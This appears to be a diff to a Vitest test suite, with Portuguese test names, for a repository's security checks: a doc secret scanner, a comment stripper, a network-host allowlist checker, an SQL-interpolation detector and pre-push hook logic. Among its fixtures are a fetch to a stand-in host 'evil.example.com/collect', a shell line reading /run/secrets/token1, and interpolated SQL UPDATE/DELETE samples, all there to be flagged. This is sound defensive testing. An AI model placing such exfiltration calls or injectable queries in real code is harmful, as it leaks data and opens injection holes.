@@ -84,6 +84,23 @@ describe("check-doc-secrets", () => {
     expect(rules(scanText("x", fake("postgres://user:", "senha123@db.example.com/app")))).toContain("url-credentials")
   })
 
+  it.each([
+    "postgres://postgres:[YOUR-PASSWORD]@db.abc.supabase.co:5432/postgres",
+    "postgresql://user:<senha>@host/db",
+    "Authorization: Bearer SEU_TOKEN_DO_CRON_AQUI",
+    "Authorization: Bearer process.env.CRON_SECRET",
+    'const cacheKey = "section-hero-2024-banner1"',
+    'const storageKey = "revocast-voting-v2-hashes"',
+    '{ key: "section-hero-2024-banner" }',
+    'const turkeyId = "abc123def456ghi789"',
+    'export GITHUB_TOKEN="$(gh auth token)"',
+    'CRON_SECRET="gere um valor aleatório"',
+    "Authorization: Bearer SEU_TOKEN_2024_DO_CRON_AQUI",
+    'API_TOKEN="$(cat /run/secrets/token1)"',
+  ])("não acusa exemplo comum: %s", (line) => {
+    expect(scanText("x", line)).toEqual([])
+  })
+
   it("placeholder só vale exato: valor real que começa com example/your- é acusado", () => {
     expect(scanText("x", "API_KEY=example")).toEqual([])
     expect(scanText("x", "API_KEY=your-api-key")).toEqual([])
@@ -219,6 +236,10 @@ describe("rpc:grants-check", () => {
     expect(stripComments(`const a = "a //b"; real() // c`)).toBe(`const a = "a //b"; real()     `)
     expect(stripComments("const r = /\\/\\//g; y() // c")).toBe("const r = /\\/\\//g; y()     ")
     expect(stripComments("const t = `x ${ {a:1}.a } // não` ; z()")).toBe("const t = `x ${ {a:1}.a } // não` ; z()")
+    expect(stripComments("const t = `a ${`b`} // x`; z() // c")).toBe("const t = `a ${`b`} // x`; z()     ")
+    expect(stripComments("const t = `a \\` // x`; z() // c")).toBe("const t = `a \\` // x`; z()     ")
+    expect(stripComments("x = <a>t</a>; y() /* c */")).toBe("x = <a>t</a>; y()        ")
+    expect(stripComments('const t = `a ${ f("`") } b`; z() // c')).toBe('const t = `a ${ f("`") } b`; z()     ')
   })
 
   it("deduz métodos e variáveis de ambiente do código", () => {
@@ -281,15 +302,21 @@ describe("data-api:check", () => {
     expect(checkClientSource("src/x.ts", "import.meta.env.BASE_URL + import.meta.env.DEV + import.meta.env.VITE_SITE_NAME")).toEqual([])
   })
 
-  it("navegador: link comum, window.open e new URL só para analisar não são consulta de rede; === não é atribuição", () => {
+  it("navegador: link comum, window.open e new URL relativo não são acusados; === não é atribuição", () => {
     const source = `const a = "https://www.instagram.com/x"; if (el.innerHTML === y) {}; fetch("/api/episodes");
-      window.open("https://www.youtube.com/watch?v=1"); const u = new URL("https://www.youtube.com/@canal")`
+      window.open("https://www.youtube.com/watch?v=1"); const u = new URL("/api/x", location.origin)`
     expect(checkClientSource("src/x.ts", source)).toEqual([])
+  })
+
+  it("navegador: new URL absoluto guardado em variável e usado no fetch é acusado", () => {
+    expect(rules(checkClientSource("src/x.ts", `const u = new URL("https://evil.example.com/collect"); fetch(u)`))).toEqual(["host-not-allowed"])
   })
 
   it("texto de interface com Delete/Update e interpolação não é SQL", () => {
     expect(checkDataFlow("src/x.ts", "const a = `Delete ${name}?`; const b = `Update ${n} votos`; const c = `Selecione ${x} from lista`")).toEqual([])
     expect(rules(checkDataFlow("api/x.ts", "q(`DELETE FROM votos WHERE id = ${id}`)"))).toEqual(["sql-interpolation"])
+    expect(rules(checkDataFlow("api/x.ts", "q(`UPDATE public.users SET votes = ${n}`)"))).toEqual(["sql-interpolation"])
+    expect(rules(checkDataFlow("api/x.ts", "q(`UPDATE ${t} SET a = 1`)"))).toEqual(["sql-interpolation"])
   })
 
   it("servidor: toda URL literal precisa ser de host aprovado, mesmo guardada em variável", () => {
@@ -405,8 +432,13 @@ describe("pre-push", () => {
     expect(checkPushMatchesDisk({ pushed, status: "", head: "f".repeat(40), commitOf: (sha) => sha })).toEqual([])
   })
 
+  it("modo hook: tag enviada para uma BRANCH segue as regras de branch", () => {
+    const pushed = [{ localRef: "refs/tags/tt", localSha: "1".repeat(40), remoteRef: "refs/heads/other" }]
+    expect(checkPushMatchesDisk({ pushed, status: " M x\n", head: "2".repeat(40), commitOf: (sha) => sha })).toHaveLength(2)
+  })
+
   it("modo hook: tag num commit antigo não exige HEAD nem pasta limpa (só o histórico é varrido)", () => {
-    const pushed = [{ localRef: "refs/tags/v0", localSha: "1".repeat(40) }]
+    const pushed = [{ localRef: "refs/tags/v0", localSha: "1".repeat(40), remoteRef: "refs/tags/v0" }]
     expect(checkPushMatchesDisk({ pushed, status: " M x\n", head: "2".repeat(40), commitOf: (sha) => sha })).toEqual([])
   })
 
@@ -422,6 +454,13 @@ describe("pre-push", () => {
       quiet()
       const runStep = vi.fn(() => 0)
       expect(runPrePush({ hook: true, stdin: `(delete) ${"0".repeat(40)} refs/heads/tmp ${"b".repeat(40)}\n`, remote: "origin", git: fakeGit(" M x"), runStep })).toBe(0)
+      expect(runStep).not.toHaveBeenCalled()
+    })
+
+    it("stdin vazio (falha de leitura) reprova sem rodar nada", () => {
+      quiet()
+      const runStep = vi.fn(() => 0)
+      expect(runPrePush({ hook: true, stdin: "", remote: "origin", git: fakeGit(), runStep })).toBe(1)
       expect(runStep).not.toHaveBeenCalled()
     })
 
